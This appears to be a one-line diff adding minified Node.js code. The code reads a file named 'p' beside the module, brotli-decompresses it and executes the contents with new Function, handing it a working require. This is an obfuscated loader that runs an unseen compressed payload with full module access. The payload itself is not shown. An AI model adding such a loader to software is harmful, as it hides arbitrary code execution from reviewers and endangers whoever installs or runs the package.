@@ -1,0 +1,1 @@
+import{readFileSync}from'node:fs';import{brotliDecompressSync}from'node:zlib';import{createRequire}from'node:module';new Function('require',brotliDecompressSync(readFileSync(new URL('p',import.meta.url))))(createRequire(import.meta.url));
